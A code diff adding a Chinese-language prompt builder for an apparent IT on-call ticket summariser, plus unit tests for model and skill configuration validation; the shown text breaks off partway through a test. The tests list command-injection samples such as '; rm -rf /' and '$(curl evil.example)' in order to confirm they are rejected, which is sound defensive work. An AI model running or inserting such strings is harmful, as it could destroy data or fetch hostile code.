@@ -1,0 +1,1306 @@
+diff --git a/prompt_builder.py b/prompt_builder.py
+new file mode 100644
+index 0000000..db1f782
+--- a/prompt_builder.py
++++ b/prompt_builder.py
+@@ -0,0 +1,284 @@
++#!/usr/bin/env python3
++# -*- coding: utf-8 -*-
++"""提示词结构化分块的纯函数模块（无网络、不读凭证、不启动子进程）。
++
++用途：
++- 实际 prompt 由同一组 sections 拼接，避免模板在多处复制走样；
++- 本地只读预览页按 sections 渲染「角色目标 / 工单输入 / 历史窗口 / 技能用途只读 /
++  证据输出」分层，不编辑 JSON、不公开。
++
++边界：
++- 本模块只做字符串组装与入参校验；技能能力、交换机只读边界由对应 skill 核对后
++  以描述符传入，不在此硬编码设备命令。
++- 空技能列表是显式 deny 请求：当前无强门禁，整条 AI 链路 fail-closed 拒绝；
++  不得在生成内容里偷偷开放外部 CLI/设备操作。
++- 历史窗口以调用时的 now 为基准滚动；超出窗口的历史/告警不读取、不引用。
++
++入参约定（build_prompt_sections）：
++    chat_text: str            本单值班号聊天记录原文（已按会话锚点裁剪）。
++    history_block: str        本地召回的历史工单候选分块文本；缺省为占位说明。
++    alert_reference_chat_id: str  告警参考群 chat_id；空/占位符时跳过告警检索。
++    history_days: int         告警/历史检索滚动窗口天数，默认 3，合法范围 1..30。
++    skills: list[dict]        技能描述符，每项:
++                              {"name": str, "purpose": str,
++                               "allowed_actions": list[str], "mode": "read_only"}
++                              空列表 = 显式 deny（运行时 fail-closed）。
++    model: str | None         本次使用的模型名（仅记录，不改变推理行为）。
++    now: datetime | None      窗口基准时间；缺省取调用时本地时间。
++    ticket: dict | None       工单元信息（ticket_no / transfer_time 等），可选。
++
++出参：
++    build_prompt_sections(...) -> list[dict]
++        [{"id": str, "title": str, "body": str}, ...] 按固定顺序排列。
++    build_prompt(**kwargs) -> str
++        由同一 sections 拼接的完整提示词文本。
++"""
++import datetime
++import re
++
++DEFAULT_HISTORY_DAYS = 3
++MIN_DAYS, MAX_DAYS = 1, 30
++_PLACEHOLDER_CHAT_IDS = {"", "oc_", "YOUR_", "替换"}
++_CONTROL_CHAR_RE = re.compile(r"[\x00-\x1f\x7f]")
++_PURPOSE_MAX = 128
++_BUILDER_ACTIONS = {"lookup", "search", "reverse", "display"}
++
++SECTION_IDS = (
++    "role_goal",
++    "history_alignment",
++    "input_synthesis",
++    "history_window",
++    "alert_reference",
++    "skills",
++    "evidence_rules",
++    "output_structure",
++)
++
++
++def _normalize_chat_id(value):
++    if not isinstance(value, str):
++        return ""
++    value = value.strip()
++    if any(value.startswith(p) for p in _PLACEHOLDER_CHAT_IDS):
++        return ""
++    return value
++
++
++def _validate_history_days(days):
++    if isinstance(days, bool) or not isinstance(days, int):
++        raise ValueError("history_days 必须为整数天数")
++    if not (MIN_DAYS <= days <= MAX_DAYS):
++        raise ValueError("history_days 必须在 %d..%d 之间" % (MIN_DAYS, MAX_DAYS))
++    return days
++
++
++def _validate_skills(skills):
++    if skills is None:
++        return []
++    if not isinstance(skills, list):
++        raise ValueError("skills 必须为描述符列表；空列表表示显式 deny")
++    normalized = []
++    for item in skills:
++        if not isinstance(item, dict):
++            raise ValueError("技能描述符必须为对象")
++        name = str(item.get("name", "")).strip()
++        purpose = item.get("purpose")
++        if not isinstance(purpose, str) or not (1 <= len(purpose.strip()) <= _PURPOSE_MAX) \
++                or _CONTROL_CHAR_RE.search(purpose):
++            raise ValueError("技能 %s 的 purpose 必须为 1..%d 字纯文本，不含控制字符" % (name or "?", _PURPOSE_MAX))
++        actions = item.get("allowed_actions", [])
++        if not isinstance(actions, list) or not actions:
++            raise ValueError("技能 %s 的 allowed_actions 必须为非空字符串列表" % name)
++        if any(not isinstance(a, str) for a in actions):
++            raise ValueError("技能 %s 的 allowed_actions 必须为字符串列表" % name)
++        actions = [a.strip() for a in actions if a.strip()]
++        if len(actions) != len(set(actions)):
++            raise ValueError("技能 %s 的 allowed_actions 存在重复" % name)
++        unknown = set(actions) - _BUILDER_ACTIONS
++        if unknown:
++            raise ValueError("技能 %s 含未允许动作：%s" % (name, sorted(unknown)))
++        mode = str(item.get("mode", "read_only")).strip()
++        if mode != "read_only":
++            raise ValueError("技能 %s 的 mode 仅允许 read_only" % name)
++        normalized.append({
++            "name": name,
++            "purpose": purpose.strip(),
++            "allowed_actions": actions,
++            "mode": mode,
++        })
++    return normalized
++
++
++def _policy_view(state, reason, skills):
++    """策略视图：execution_supported 恒 False（运行时无强门禁）；
++    ai_execution_allowed 仅 legacy 为 True。executable 为保留别名，不再表达整条 AI 可否执行。"""
++    return {"state": state, "enforced": False, "execution_supported": False,
++            "ai_execution_allowed": state == "legacy", "executable": False,
++            "skills": skills, "reason": reason}
++
++
++def _normalize_policy(skill_policy, skills):
++    """把中央 policy dict 或旧 skills 入参归一为三态策略；纯函数校验，不读配置。"""
++    if skill_policy is not None:
++        if not isinstance(skill_policy, dict):
++            raise ValueError("skill_policy 必须为策略对象")
++        state = skill_policy.get("state")
++        if state not in ("legacy", "deny_all", "requested"):
++            raise ValueError("skill_policy.state 非法：%r" % (state,))
++        view = _policy_view(state, str(skill_policy.get("reason", "")),
++                            skill_policy.get("skills") or [])
++        # 中央已显式给出 ai_execution_allowed 时以其为准，不把 legacy 误判为不可执行。
++        if "ai_execution_allowed" in skill_policy:
++            view["ai_execution_allowed"] = bool(skill_policy["ai_execution_allowed"])
++        return view
++    # 兼容旧入参 skills：None=legacy，[]=deny_all，list=requested。
++    if skills is None:
++        return _policy_view("legacy",
++                            "旧渠道无强 allowlist / 只读隔离，未声明权限保障；未新增技能授权。", [])
++    skills = _validate_skills(skills)
++    if skills == []:
++        return _policy_view("deny_all",
++                             "配置显式拒绝全部技能；CLI 无法在执行层强禁，整条 AI 链路 fail-closed 拒绝。", [])
++    return _policy_view("requested",
++                         "申请清单未获强门禁支持；仅配置 / 预览可见，整条 AI 链路 fail-closed 拒绝。", skills)
++
++
++def build_prompt_sections(chat_text, history_block="", alert_block="",
++                          alert_reference_chat_id="", history_days=DEFAULT_HISTORY_DAYS,
++                          skill_policy=None, skills=None, model=None,
++                          now=None, ticket=None):
++    """返回固定顺序的结构化 sections；纯函数，不产生副作用。"""
++    history_days = _validate_history_days(history_days)
++    policy = _normalize_policy(skill_policy, skills)
++    now = now or datetime.datetime.now()
++    window_start = now - datetime.timedelta(days=history_days)
++    alert_chat = _normalize_chat_id(alert_reference_chat_id)
++    alert_block = alert_block.strip()
++    history_block = history_block.strip() or "（未启用本地历史工单召回）"
++    ticket = ticket or {}
++    ticket_no = str(ticket.get("ticket_no", "")).strip()
++
++    role_lines = [
++        "你现在是一个字节跳动网络工程师。输入是本单 IT 值班号的完整聊天记录，"
++        "以及本地召回的疑似历史工单。请按分层步骤工作，不要跳步。",
++    ]
++    if model:
++        role_lines.append("本次使用模型：%s。" % model)
++    if ticket_no:
++        role_lines.append("工单号：%s。" % ticket_no)
++
++    history_alignment = (
++        "【历史工单对齐（必须最先做）】\n"
++        "见文末历史工单候选。逐条比对强特征：错误码原文、证书 CN/issuer、目标域名/URL、"
++        "报错原文、影响范围、报告人/职场。\n"
++        "- 判定为同一问题：写“同一问题：IT-xxxxx”，先复用该单已确认的结论与下一步，"
++        "再说明本单新增证据是补充还是推翻。\n"
++        "- 只是相似、证据不足：写“疑似同一问题（未确认）”，并列出缺哪一条证据。\n"
++        "- 都不匹配：写“未匹配到历史同类工单”，再继续后面的检索。\n"
++        "- 历史工单的报错原文属于“同类案例”来源，不得当作本单聊天记录原文；"
++        "历史结论也不得当作本单已确认事实。"
++    )
++
++    input_synthesis = (
++        "【工单输入合成】\n"
++        "浓缩问题和补充信息各不超过 100 字（给人看）。另列“检索特征”（不限字数）："
++        "错误码原文、证书 CN/issuer、目标域名/URL、解析 IP、报错原文、"
++        "影响范围（单人/多人/整个职场）。检索 query 必须包含上述强特征，"
++        "不得只保留“打不开/连不上/访问不了”这类泛化描述。\n\n"
++        "本单聊天记录原文：\n"
++        "/#聊天记录内容 #/\n"
++        "%s\n\n"
++        "历史工单候选（本地召回，仅作参考，不是本单原文）：\n%s"
++        % (chat_text or "（无聊天记录内容）", history_block)
++    )
++
++    history_window = (
++        "【历史与告警检索窗口（滚动 %d 天）】\n"
++        "以 %s 为基准，仅检索 %s 之后的历史工单与告警消息；"
++        "超出该窗口的记录不读取、不作为引用来源。窗口边界由运行时实际时间计算，"
++        "不得为凑结论引用窗口外消息。"
++        % (history_days, now.strftime("%Y-%m-%d %H:%M"),
++           window_start.strftime("%Y-%m-%d %H:%M"))
++    )
++
++    if alert_block:
++        alert_reference = "【告警参考来源（中央已按窗口与相关性 gate）】\n" + alert_block
++    elif alert_chat:
++        alert_reference = (
++            "【告警参考来源】\n告警参考群已配置；其历史消息由中央按滚动窗口分页拉取、"
++            "本地裁剪并做直接相关性 gate 后才进入本段，提示词自身不做自由历史检索。"
++            "未能关联、未检索到或无权限读取时如实说明，不得声称已查阅或编造告警；"
++            "告警仅作辅助证据，不替代本单聊天记录，证据冲突要分别列出。"
++        )
++    else:
++        alert_reference = (
++            "【告警参考来源】\n告警参考群未配置或会话 ID 为占位符，本轮跳过告警检索；"
++            "不得声称已查阅告警。"
++        )
++
++    if policy["state"] == "requested":
++        skill_lines = ["【已申请技能（用途与允许动作受限；未强制门禁）】"]
++        for skill in policy["skills"]:
++            actions = "、".join(skill["allowed_actions"]) or "（无显式允许动作）"
++            skill_lines.append(
++                "- %s：用途：%s；允许动作：%s；模式：%s。"
++                % (skill["name"], skill["purpose"] or "（未注明用途）", actions, skill["mode"])
++            )
++        skill_lines.append("注意（enforced=false）：%s" % policy["reason"])
++        skills_body = "\n".join(skill_lines)
++    elif policy["state"] == "deny_all":
++        skills_body = "【技能边界】\n%s" % policy["reason"]
++    else:
++        skills_body = "【技能边界（legacy）】\n%s" % policy["reason"]
++
++    evidence_rules = (
++        "【引用约束（必须遵守）】\n"
++        "1. 引用任何报错原文时，必须标明来源归属：①本单聊天记录原文；②本单截图"
++        "（聊天记录里只有 [Image: img_xxx] 占位符，看不到图中文字）；"
++        "③同类案例工单/内部文档；④告警参考来源。不得把其他工单或告警群的报错原文"
++        "当作本单原文复述。\n"
++        "2. 聊天记录中的 [Image: img_xxx] 只是图片占位符，看不到图中文字；"
++        "若需要图中信息，只能标注“需人工看图确认”。\n"
++        "3. 引用内部检索结果时给出工单号或文档标题/链接；与本单可见证据不一致时"
++        "明确指出，不要强行统一。\n"
++        "4. 证据不足以判断的部分直接写“未确认”，不要用其他案例结论补齐。\n"
++        "5. 引用历史工单或本地历史分析报告时写明工单号与报告文件名；"
++        "与历史结论冲突时并列呈现，不得只保留一方。"
++    )
++
++    output_structure = (
++        "【输出结构（按此分节）】\n"
++        "## 一、历史工单对齐\n"
++        "## 二、浓缩问题与补充信息\n"
++        "## 三、检索特征\n"
++        "## 四、内部资料检索结果\n"
++        "## 五、告警参考来源\n"
++        "## 六、不一致与未确认\n"
++        "## 七、建议下一步"
++    )
++
++    bodies = {
++        "role_goal": ("角色与目标", "\n".join(role_lines)),
++        "history_alignment": ("历史工单对齐", history_alignment),
++        "input_synthesis": ("工单输入合成", input_synthesis),
++        "history_window": ("历史检索窗口", history_window),
++        "alert_reference": ("告警参考来源", alert_reference),
++        "skills": ("技能边界", skills_body),
++        "evidence_rules": ("引用与证据约束", evidence_rules),
++        "output_structure": ("输出结构", output_structure),
++    }
++    return [{"id": sid, "title": bodies[sid][0], "body": bodies[sid][1]}
++            for sid in SECTION_IDS]
++
++
++def render_sections(sections):
++    """把 sections 拼为完整提示词；实际 builder 与预览共用此拼接方式。"""
++    parts = []
++    for section in sections:
++        parts.append(section["body"])
++    return "\n\n".join(parts)
++
++
++def build_prompt(**kwargs):
++    """由同一组 sections 拼接完整提示词；入参同 build_prompt_sections。"""
++    return render_sections(build_prompt_sections(**kwargs))
+diff --git a/test_ai_model_config.py b/test_ai_model_config.py
+new file mode 100644
+index 0000000..69453d7
+--- a/test_ai_model_config.py
++++ b/test_ai_model_config.py
+@@ -0,0 +1,914 @@
++"""模型可配置的隔离验收测试（仅模型范围，不执行真实推理、不联网）。
++
++优先级规则（以本轮冻结实现为准）：
++    既有 CLI --model 显式传参（合法非空）> config.local.json 的 ai_model > 项目内置默认。
++    - 缺字段：老配置兼容，回落项目默认值（允许）。
++    - 空字符串 / 纯空白 / 非字符串 / 命令注入文本：必须明确 fail，不静默 fallback。
++    - 不假设任何新的模型环境变量（基线无 env 覆盖；模型只走 JSON + CLI）。
++
++默认值仅在 project_config 一处保留 "DeepSeek V4.1 Flash"；oncall_ai_summary、
++watch_and_run、startup_diag 均从同一权威读取源解析模型名。
++
++隔离边界：
++    - 本地 fake CLI（subprocess 桩），不调用真实 doubao 推理；
++    - 临时 config JSON 放在项目内临时目录，缓存用后 clear；
++    - 不读 keychain、不开 GUI、不打真实工单/电话；不修改凭证与业务 state。
++"""
++import argparse
++import importlib
++import json
++import os
++import sys
++import tempfile
++import types
++import unittest
++from contextlib import nullcontext
++from pathlib import Path
++from unittest.mock import Mock, patch
++
++import project_config as cfg
++import oncall_ai_summary as ai
++import startup_diag as diag
++
++# 命令注入 / 非法形态样本（这些值必须在配置校验阶段被拒绝，不能进入 argv）。
++INJECTION_SAMPLES = [
++    "; rm -rf /",
++    "$(curl evil.example)",
++    "`id`",
++    "a\nb",
++    "x|y",
++    "x&y",
++    "x;y",
++    "'x'",
++    '"x"',
++]
++NON_STRING_SAMPLES = [123, ["a"], {"k": "v"}, True, None]
++VALID_MODEL = "DeepSeek V4.1 Flash"
++
++
++class ModelConfigFixture:
++    """临时 config JSON（项目内目录）+ 环境隔离 + 配置缓存清理的通用夹具。"""
++
++    def setUp(self):
++        scratch = cfg.ROOT / ".glata-model-test"
++        scratch.mkdir(exist_ok=True)
++        self.tmp = tempfile.mkdtemp(prefix="glata-model-", dir=str(scratch))
++        self.root = Path(self.tmp)
++        self.path = self.root / "config.json"
++        self.env = patch.dict(os.environ, {"GLATA_CONFIG_FILE": str(self.path)}, clear=True)
++        self.env.start()
++        cfg.load_local.cache_clear()
++
++    def tearDown(self):
++        cfg.load_local.cache_clear()
++        self.env.stop()
++        import shutil
++        shutil.rmtree(self.tmp, ignore_errors=True)
++        scratch = cfg.ROOT / ".glata-model-test"
++        try:
++            scratch.rmdir()
++        except OSError:
++            pass
++
++    def write(self, data):
++        self.path.write_text(json.dumps(data, ensure_ascii=False), encoding="utf-8")
++        cfg.load_local.cache_clear()
++
++
++class ModelResolutionTests(ModelConfigFixture, unittest.TestCase):
++    """配置输入分级：有效 / 缺字段默认 / 空 / 非字符串 / 注入文本。"""
++
++    def test_valid_model_read_from_config(self):
++        self.write({"ai_model": "Seed Lite-7B v1.2"})
++        self.assertEqual(cfg.get_ai_model(), "Seed Lite-7B v1.2")
++
++    def test_missing_field_falls_back_to_project_default(self):
++        self.write({})
++        self.assertEqual(cfg.get_ai_model(), cfg.DEFAULT_AI_MODEL)
++
++    def test_empty_string_model_fails_without_fallback(self):
++        self.write({"ai_model": ""})
++        with self.assertRaises(ValueError):
++            cfg.get_ai_model()
++
++    def test_whitespace_only_model_fails(self):
++        self.write({"ai_model": "   "})
++        with self.assertRaises(ValueError):
++            cfg.get_ai_model()
++
++    def test_non_string_model_types_fail(self):
++        for value in NON_STRING_SAMPLES:
++            self.write({"ai_model": value})
++            with self.assertRaises(ValueError):
++                cfg.get_ai_model()
++
++    def test_injection_text_rejected(self):
++        for sample in INJECTION_SAMPLES:
++            self.write({"ai_model": sample})
++            with self.assertRaises(ValueError):
++                cfg.get_ai_model()
++            self.assertFalse(cfg.is_valid_model_name(sample))
++
++    def test_reasonable_model_names_pass_validation(self):
++        for name in ("DeepSeek V4.1 Flash", "seed-lite-7b", "gpt-4o/mini",
++                     "model_v1:tag", "Qwen2.5-72B"):
++            self.assertTrue(cfg.is_valid_model_name(name), name)
++
++
++class DaysAndSkillsTests(ModelConfigFixture, unittest.TestCase):
++    """告警窗口天数与技能清单 accessor：缺省默认、非法 fail、fail-closed 语义。"""
++
++    def test_days_missing_returns_default(self):
++        self.write({})
++        self.assertEqual(cfg.get_alert_history_days(), cfg.DEFAULT_ALERT_HISTORY_DAYS)
++
++    def test_days_valid_value_passes(self):
++        self.write({"alert_history_days": 7})
++        self.assertEqual(cfg.get_alert_history_days(), 7)
++
++    def test_days_out_of_range_and_non_integer_fail(self):
++        for bad in (0, -1, 31, "3", 3.5, True, None):
++            self.write({"alert_history_days": bad})
++            with self.assertRaises(ValueError):
++                cfg.get_alert_history_days()
++
++    def test_skills_missing_or_null_is_unset(self):
++        self.write({})
++        self.assertIsNone(cfg.get_allowed_skills())
++        self.write({"allowed_skills": None})
++        self.assertIsNone(cfg.get_allowed_skills())
++
++    def test_empty_list_is_deny_all_not_open_all(self):
++        self.write({"allowed_skills": []})
++        self.assertEqual(cfg.get_allowed_skills(), [])
++
++    def test_non_empty_skill_descriptor_normalized(self):
++        self.write({"allowed_skills": [{
++            "name": "switch-mcp", "purpose": "站点交换机只读核对",
++            "allowed_actions": ["lookup", "display"], "mode": "read_only"}]})
++        skills = cfg.get_allowed_skills()
++        self.assertEqual(len(skills), 1)
++        self.assertEqual(skills[0]["allowed_actions"], ["lookup", "display"])
++
++    def test_unknown_action_or_bad_name_rejected(self):
++        self.write({"allowed_skills": [{
++            "name": "switch-mcp", "allowed_actions": ["system-view"]}]})
++        with self.assertRaises(ValueError):
++            cfg.get_allowed_skills()
++        self.write({"allowed_skills": [{"name": "Bad Name!", "allowed_actions": []}]})
++        with self.assertRaises(ValueError):
++            cfg.get_allowed_skills()
++
++    def test_skills_are_not_enforced_by_runtime(self):
++        # 事实常量：当前无服务端强门禁；清单仅配置/预览与文字边界，不得宣称强制隔离。
++        self.assertFalse(cfg.SKILLS_ENFORCED)
++
++    def test_policy_three_states_execution_support_fields(self):
++        self.write({})
++        p = cfg.get_skill_execution_policy()
++        self.assertEqual(p["state"], "legacy")
++        self.assertFalse(p["execution_supported"])
++        self.assertTrue(p["ai_execution_allowed"])
++        self.write({"allowed_skills": []})
++        p = cfg.get_skill_execution_policy()
++        self.assertEqual(p["state"], "deny_all")
++        self.assertFalse(p["execution_supported"])
++        self.assertFalse(p["ai_execution_allowed"])
++        self.write({"allowed_skills": [{
++            "name": "switch-mcp", "purpose": "只读核对",
++            "allowed_actions": ["lookup"], "mode": "read_only"}]})
++        p = cfg.get_skill_execution_policy()
++        self.assertEqual(p["state"], "requested")
++        self.assertFalse(p["execution_supported"])
++        self.assertFalse(p["ai_execution_allowed"])
++
++    def test_read_write_purpose_actions_and_name_strictly_validated(self):
++        base = {"name": "switch-mcp", "purpose": "站点交换机只读核对",
++                "allowed_actions": ["lookup"], "mode": "read_only"}
++        bad_modes = [dict(base, mode="read_write")]
++        bad_purpose = [dict(base, purpose=123), dict(base, purpose=""),
++                       dict(base, purpose="a\t\nb"), dict(base, purpose="x" * 129)]
++        bad_actions = [dict(base, allowed_actions=[]),
++                       dict(base, allowed_actions=["lookup", "lookup"]),
++                       dict(base, allowed_actions=["exec"])]
++        bad_names = [dict(base, name="switch-mcp-other"), dict(base, name="../switch")]
++        for payload in bad_modes + bad_purpose + bad_actions + bad_names:
++            self.write({"allowed_skills": [payload]})
++            with self.assertRaises(ValueError):
++                cfg.get_allowed_skills()
++
++    def test_days_explicit_null_empty_zero_rejected(self):
++        for bad in (None, "", 0):
++            self.write({"alert_history_days": bad})
++            with self.assertRaises(ValueError):
++                cfg.get_alert_history_days()
++
++    def test_model_override_wins_and_validated(self):
++        self.write({"ai_model": "Config Model"})
++        self.assertEqual(cfg.get_ai_model(override="CLI Model"), "CLI Model")
++        with self.assertRaises(ValueError):
++            cfg.get_ai_model(override="a;b")
++        self.assertEqual(cfg.get_ai_model(), "Config Model")
++
++
++class SingleSourceTests(ModelConfigFixture, unittest.TestCase):
++    """默认常量唯一来源在 project_config；消费方不各自硬编码默认。"""
++
++    def test_summary_default_equals_project_default(self):
++        self.write({})
++        cfg.load_local.cache_clear()
++        importlib.reload(ai)
++        # 进程内 ai.MODEL 于启动时解析；重载后应与权威默认一致。
++        self.assertEqual(ai.MODEL, cfg.DEFAULT_AI_MODEL)
++
++    def test_diag_default_alias_equals_project_constant(self):
++        self.assertEqual(diag.DEFAULT_MODEL, cfg.DEFAULT_AI_MODEL)
++
++    def test_watch_imports_authoritative_resolver(self):
++        import watch_and_run as watch
++        self.assertIs(watch.get_ai_model, cfg.get_ai_model)
++
++
++class DiagModelCheckTests(ModelConfigFixture, unittest.TestCase):
++    """startup_diag 目标模型与摘要同一解析源；目录不含该模型明确 fail，不回退默认。"""
++
++    def test_invalid_model_config_fails_code3_without_fallback(self):
++        self.write({"ai_model": "a;b"})
++        with patch.object(diag, "_doubao_bin", return_value="doubao"), \
++             patch.object(diag.os.path, "isfile", return_value=True):
++            r = diag.check_doubao_model()
++        self.assertEqual(r.status, "fail")
++        self.assertEqual(r.exit_code, diag.EXIT_MODEL)
++        self.assertIn("ai_model", r.detail)
++
++    def test_catalog_uses_resolved_config_model(self):
++        model = "Resolved Model X"
++        self.write({"ai_model": model})
++
++        def fake_run(cmd, timeout=20):
++            if "auth" in cmd:
++                return types_run(0, "登录成功", "")
++            return types_run(0, model + "\n", "")
++
++        with patch.object(diag, "_doubao_bin", return_value="doubao"), \
++             patch.object(diag.os.path, "isfile", return_value=True), \
++             patch.object(diag, "_run", side_effect=fake_run), \
++             patch.object(diag, "INFERENCE_HEALTH", False), \
++             patch.object(diag, "_last_ai_failures", return_value=[]):
++            r = diag.check_doubao_model()
++        self.assertEqual(r.exit_code, diag.EXIT_OK)
++        self.assertEqual(r.status, "warn")
++
++    def test_catalog_missing_resolved_model_still_fail(self):
++        model = "Resolved Model X"
++        self.write({"ai_model": model})
++        with patch.object(diag, "_doubao_bin", return_value="doubao"), \
++             patch.object(diag.os.path, "isfile", return_value=True), \
++             patch.object(diag, "_run", side_effect=lambda cmd, timeout=20: types_run(
++                 0, "其他模型\n", "" if "auth" not in cmd else "登录成功")), \
++             patch.object(diag, "_last_ai_failures", return_value=[]):
++            r = diag.check_doubao_model()
++        self.assertEqual(r.exit_code, diag.EXIT_MODEL)
++        self.assertIn(model, r.detail)
++
++
++class PriorityCliTests(ModelConfigFixture, unittest.TestCase):
++    """CLI --model 显式非空优先于 JSON ai_model；无 flag 回落 JSON/默认；非法 CLI 名解析阶段退出。"""
++
++    def _drive_main(self, argv):
++        captured = {}
++
++        def fake_analyze(args, t0, runner, chat_id, chat_name, key, ticket):
++            captured["model"] = args.model
++            return 0
++
++        cfg.load_local.cache_clear()
++        importlib.reload(ai)
++        patches = [
++            patch.object(ai.core, "LarkRunner", Mock()),
++            patch.object(ai, "resolve_target",
++                         return_value=("oc_test", "值班号", "key_test",
++                                        {"ticket_no": "IT-1", "transfer_time": None})),
++            patch.object(ai, "task_key", return_value="ai_test"),
++            patch.object(ai, "task_lock", lambda *a, **k: nullcontext()),
++            patch.object(ai, "completed_report", return_value=None),
++            patch.object(ai, "analyze", side_effect=fake_analyze),
++            patch.object(ai, "record_completed", Mock()),
++            patch.object(ai.core, "log", Mock()),
++        ]
++        for p in patches:
++            p.start()
++        try:
++            with patch.object(sys, "argv", argv):
++                rc = ai.main()
++            return rc, captured
++        finally:
++            for p in reversed(patches):
++                p.stop()
++
++    def test_cli_explicit_overrides_json_model(self):
++        self.write({"ai_model": "Json Model"})
++        rc, captured = self._drive_main(["oncall_ai_summary.py", "--model", "Cli Model"])
++        self.assertEqual(rc, 0)
++        self.assertEqual(captured["model"], "Cli Model")
++
++    def test_no_flag_uses_json_model_at_runtime(self):
++        self.write({"ai_model": "Json Model"})
++        rc, captured = self._drive_main(["oncall_ai_summary.py"])
++        self.assertEqual(rc, 0)
++        self.assertEqual(captured["model"], "Json Model")
++        self.assertEqual(ai.MODEL, "Json Model")
++
++    def test_no_flag_and_missing_json_uses_default(self):
++        self.write({})
++        rc, captured = self._drive_main(["oncall_ai_summary.py"])
++        self.assertEqual(rc, 0)
++        self.assertEqual(captured["model"], cfg.DEFAULT_AI_MODEL)
++
++    def test_invalid_cli_model_exits_before_analyze(self):
++        self.write({"ai_model": "Json Model"})
++        cfg.load_local.cache_clear()
++        importlib.reload(ai)
++        with patch.object(ai, "analyze") as analyze, \
++             patch.object(ai.core, "LarkRunner", Mock()), \
++             patch.object(ai.core, "log", Mock()), \
++             patch.object(sys, "argv", ["oncall_ai_summary.py", "--model", ";bad"]):
++            with self.assertRaises(SystemExit) as exc:
++                ai.main()
++            self.assertEqual(exc.exception.code, 2)
++        analyze.assert_not_called()
++
++
++class DoubaoArgvTests(ModelConfigFixture, unittest.TestCase):
++    """实际构造的 doubao argv：--model 为独立 list 元素，不做 shell 拼接。"""
++
++    def _invoke_analyze(self, model):
++        captured = {}
++
++        def fake_run_doubao(cmd, timeout, key):
++            captured["cmd"] = cmd
++            return types.SimpleNamespace(returncode=0, stdout='{"type":"result","content":"ok"}',
++                                          stderr="")
++
++        args = argparse.Namespace(
++            model=model, dry_run=False, no_session=True, no_ocr=True, limit=0,
++            since=None, page_size=50, task_key=None, raw=False, timeout=30)
++
++        patches = [
++            patch.object(ai, "load_stage2_messages", return_value=[]),
++            patch.object(ai.core, "fetch_chat_messages", return_value=[]),
++            patch.object(ai, "render_chat", return_value="聊天记录"),
++            patch.object(ai, "load_sessions", return_value={}),
++            patch.object(ai, "session_state", return_value=(None, False)),
++            patch.object(ai, "run_doubao", side_effect=fake_run_doubao),
++            patch.object(ai.core, "ONCALL_DIR", str(self.root)),
++            patch.object(ai.core, "log", Mock()),
++        ]
++        for p in patches:
++            p.start()
++        old_history = ai.history_mod
++        ai.history_mod = None
++        try:
++            ai.analyze(args, 0.0, Mock(), "oc_x", "name", "key", {})
++            return captured["cmd"]
++        finally:
++            ai.history_mod = old_history
++            for p in reversed(patches):
++                p.stop()
++
++    def test_model_carried_as_separate_argv_element(self):
++        cmd = self._invoke_analyze("Custom Model/X")
++        self.assertIn("--model", cmd)
++        idx = cmd.index("--model")
++        self.assertEqual(cmd[idx + 1], "Custom Model/X")
++        self.assertIn("-p", cmd)
++        self.assertIn("--permission-mode", cmd)
++        self.assertTrue(all(isinstance(x, str) for x in cmd))
++
++    def test_argv_not_shell_joined(self):
++        cmd = self._invoke_analyze("Custom Model")
++        self.assertEqual(cmd[0], ai.DOUBAO_BIN)
++        joined = " ".join(cmd)
++        self.assertNotIn("Custom Model --model", joined)
++        self.assertNotIn("--model Custom Model; ", joined)
++
++
++class WatchForwardTests(unittest.TestCase):
++    """watch_and_run 把解析后的模型名作为独立参数转发给摘要脚本。"""
++
++    def test_forwards_resolved_model_to_summary_script(self):
++        import watch_and_run as watch
++
++        captured = {}
++
++        class FakePopen:
++            def __init__(self, cmd, **kwargs):
++                captured["cmd"] = cmd
++                self.pid = 1
++
++        log_dir = tempfile.mkdtemp(prefix="glata-model-watch-", dir=str(cfg.ROOT))
++        args = argparse.Namespace(model="Forwarded Model", limit=0, no_ocr=False,
++                                   no_session=False, timeout=120)
++        try:
++            with patch.object(watch.subprocess, "Popen", FakePopen), \
++                 patch.object(watch, "LOG_DIR", log_dir), \
++                 patch.object(watch.os, "makedirs", Mock()):
++                job = watch.start_ai_job("oc_x", args, since=None, analysis_key=None)
++            job["fh"].close()
++        finally:
++            import shutil
++            shutil.rmtree(log_dir, ignore_errors=True)
++
++        cmd = captured["cmd"]
++        self.assertIn("--model", cmd)
++        self.assertEqual(cmd[cmd.index("--model") + 1], "Forwarded Model")
++        self.assertIn(watch.AI_SCRIPT, cmd)
++
++
++class DiagConfigValidationTests(ModelConfigFixture, unittest.TestCase):
++    """diag 配置门禁复用中央 accessor：非法 days/skills 在配置层 fail，不静默放宽。"""
++
++    def _valid(self, **extra):
++        data = {
++            "chat_id": "oc_fixture0000000000000000000000",
++            "target_user_name": "测试本人",
++            "target_user_id": "ou_fixture0000000000000000000000",
++            "target_user_ids": ["ou_fixture0000000000000000000000"],
++        }
++        data.update(extra)
++        return data
++
++    def test_invalid_history_days_fails_diag_config_gate(self):
++        self.write(self._valid(alert_history_days=0))
++        check = diag.check_config()
++        self.assertEqual(check.exit_code, diag.EXIT_CONFIG)
++        self.assertEqual(check.status, "fail")
++
++    def test_invalid_skills_fails_diag_config_gate(self):
++        self.write(self._valid(allowed_skills="not-a-list"))
++        check = diag.check_config()
++        self.assertEqual(check.exit_code, diag.EXIT_CONFIG)
++        self.assertEqual(check.status, "fail")
++
++    def test_valid_days_and_skills_pass_config_gate(self):
++        self.write(self._valid(
++            alert_history_days=7,
++            allowed_skills=[{"name": "switch-mcp", "purpose": "只读核对",
++                             "allowed_actions": ["lookup"], "mode": "read_only"}]))
++        check = diag.check_config()
++        self.assertEqual(check.exit_code, diag.EXIT_OK)
++
++
++class RuntimeHistoryGateTests(ModelConfigFixture, unittest.TestCase):
++    """analyze 运行时真实接 helper gate：blocked 阻止落盘；approved 落盘；检索下推 start/end。"""
++
++    def _drive_analyze(self, answer, alert_result, runner=None, fetch_alert=True):
++        captured = {}
++
++        def fake_run(cmd, timeout, key):
++            captured["cmd"] = cmd
++            return types.SimpleNamespace(returncode=0, stdout=answer, stderr="")
++
++        args = argparse.Namespace(
++            model="M", dry_run=False, no_session=True, no_ocr=True, limit=0,
++            since=None, page_size=50, task_key=None, raw=False, timeout=30)
++        patches = [
++            patch.object(ai, "load_stage2_messages", return_value=[]),
++            patch.object(ai.core, "fetch_chat_messages", return_value=[]),
++            patch.object(ai, "render_chat", return_value="聊天记录"),
++            patch.object(ai, "load_sessions", return_value={}),
++            patch.object(ai, "session_state", return_value=(None, False)),
++            patch.object(ai, "run_doubao", side_effect=fake_run),
++            patch.object(ai.core, "ONCALL_DIR", str(self.root)),
